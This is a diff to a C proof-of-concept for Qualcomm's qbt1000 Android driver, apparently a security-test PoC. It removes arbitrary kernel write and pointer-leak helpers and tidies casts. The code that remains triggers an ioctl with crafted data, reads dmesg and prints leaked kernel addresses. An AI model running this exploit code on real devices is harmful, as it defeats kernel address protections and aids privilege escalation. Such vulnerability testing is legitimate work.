@@ -33,8 +33,6 @@
 #include <sys/types.h>
 #include <sys/types.h> /* See NOTES */
 
-static const char *dev = "/dev/qbt1000";
-
 #define QBT1000_SNS_SERVICE_ID 0x138 /* From sns_common_v01.idl */
 #define QBT1000_SNS_SERVICE_VER_ID 1
 #define QBT1000_SNS_INSTANCE_INST_ID 0
@@ -133,54 +131,12 @@ struct sockaddr_msm_ipc {
   unsigned char reserved;
 };
 
-struct qbt1000_app app = {0};
-
-static int get_fd(const char *dev_node) {
-  int fd;
-  fd = open(dev_node, O_RDWR);
-  if (fd < 0) {
-    cont = 0;
-    exit(EXIT_FAILURE);
-  }
-
-  return fd;
-}
-
-static void leak_heap_ptr(int fd) {
-  void *addr = NULL;
-  app.app_handle = (void *)&addr;
-  app.size = 32;
-  ioctl(fd, QBT1000_LOAD_APP, &app);
-}
-
-static void arb_kernel_write_load_app(int fd) {
-  struct qbt1000_app app = {0};
-
-  app.app_handle = (void *)0xABADACCE55013337;
-  ioctl(fd, QBT1000_LOAD_APP, &app);
-}
-
-static void arb_kernel_write_send_tzcmd(int fd) {
-  struct qseecom_handle hdl = {0};
-  struct qbt1000_send_tz_cmd cmd = {0};
-  int x = 0;
-
-  hdl.sbuf =
-      (void
-           *)0xffffffc0017b1b84;  // malloc(4096);//(void *) 0xABADACCE55000000;
-  cmd.app_handle = &hdl;
-  cmd.req_buf = &x;
-  cmd.rsp_buf = NULL;  // malloc(4096);
-  cmd.req_buf_len = cmd.rsp_buf_len = 4;
-
-  ioctl(fd, QBT1000_SEND_TZCMD, &cmd);
-}
+struct qbt1000_app app = {0,{0},0,0};
 
 static void recv_msgs(int fd) {
-  struct msghdr msg = {0};
-  struct iovec io = {0};
-  struct sockaddr_msm_ipc addr = {0};
-  struct msm_ipc_addr address = {0};
+  struct msghdr msg = {0,0,0,0,0,0,0};
+  struct iovec io = {0,0};
+  struct sockaddr_msm_ipc addr = {0,{0,{{0,0}}},0};
   uint8_t *ptr;
   struct qmi_header *hdr;
   int count = 1;
@@ -204,7 +160,7 @@ static void recv_msgs(int fd) {
     hdr->msg_id = SNS_QFP_OPEN_RESP_V01;
     hdr->msg_len = 3;
 
-    ptr = io.iov_base + sizeof(*hdr);
+    ptr = (void*)((char*)io.iov_base + sizeof(*hdr));
 
     *ptr = OPTIONAL_TLV_TYPE_START;
     ptr++;
@@ -218,7 +174,7 @@ static void recv_msgs(int fd) {
 #define BUILD_INSTANCE_ID(vers, ins) (((vers)&0xFF) | (((ins)&0xFF) << 8))
 static void setup_ipc_server(void) {
   int fd;
-  struct sockaddr_msm_ipc addr = {0};
+  struct sockaddr_msm_ipc addr = {0,{0,{{0,0}}},0};
   fd = socket(AF_MSM_IPC, SOCK_DGRAM, 0);
 
   if (fd < 0) {
@@ -236,21 +192,9 @@ static void setup_ipc_server(void) {
   return;
 }
 
-static void *leak_ptr(void *ignore) {
-  void *save;
-  for (int i = 0; i < 1000; i++) {
-    if (app.app_handle != NULL) {
-      save = *app.app_handle;
-      if (save != NULL) {
-        break;
-      }
-    }
-  }
-  return 0;
-}
+static void *do_ipc_crap(void *ignore) { setup_ipc_server(); return ignore; }
 
-static void *do_ipc_crap(void *ignore) { setup_ipc_server(); return 0; }
-
+int main2(void);
 int main2() {
   int i;
   int fd = open("/dev/qbt1000", O_RDWR);
@@ -258,25 +202,24 @@ int main2() {
     return 1;
   }
 
-  struct qbt1000_app app;
+  struct qbt1000_app ap;
 
   unsigned char *line = malloc(4096);
   memset(line, 0, 4096);
 
-try_again:
   system("dmesg -c");
 
-  memset(&app, 0x41, sizeof(app));
+  memset(&ap, 0x41, sizeof(ap));
 
-  app.app_handle = malloc(64);
-  if (!app.app_handle) {
+  ap.app_handle = malloc(64);
+  if (!ap.app_handle) {
     close(fd);
     return 1;
   }
 
-  ioctl(fd, QBT1000_LOAD_APP, &app);
+  ioctl(fd, QBT1000_LOAD_APP, &ap);
 
-  free(app.app_handle);
+  free(ap.app_handle);
   unsigned offset;
   unsigned bytes_leaked;
   unsigned char leaked_bytes[256];
@@ -288,15 +231,15 @@ try_again:
   bytes_leaked = 0;
   idle = 0;
   memset(leaked_bytes, 0, sizeof(leaked_bytes));
-  while (!strchr(line, '\n')) {
+  while (!strchr((const char *)line, '\n')) {
     if (klogctl(9, NULL, 0))
-      offset += klogctl(2, &line[offset], 4096);
+      offset += klogctl(2, (char *)&line[offset], 4096);
     else
       idle++;
     if (idle > 1000) return 0;
   }
 
-  char *inv = strstr(line, "qbt1000_ioctl:");
+  char *inv = strstr((const char *)line, "qbt1000_ioctl:");
   if (!inv) return 0;
   inv = strstr(inv, "App ");
   if (!inv) return 0;
@@ -320,10 +263,10 @@ try_again:
 
 #define KERN_ADDR 0xffffffc000000000
   // let's do some post-processing to see if we got some pointers
-  for (i = 0; i < bytes_leaked - (sizeof(size_t) - 1); i++) {
+  for (i = 0; (unsigned int)i < bytes_leaked - (sizeof(size_t) - 1); i++) {
     size_t *c = (size_t *)(&leaked_bytes[i]);
     if ((*c & KERN_ADDR) == KERN_ADDR) {
-      printf("KERNEL ADDRESS LEAKED = 0x%016lx\n", *c);
+      printf("KERNEL ADDRESS LEAKED = 0x%016lx\n", (unsigned long)*c);
       keep_going = 0;
     }
   }
@@ -338,7 +281,7 @@ try_again:
     if (child == 0) {
       return 0;
     } else {
-      while (child = waitpid(-1, NULL, 0)) {
+      while ((child = waitpid(-1, NULL, 0))) {
         if (errno == ECHILD) break;
       }
     }
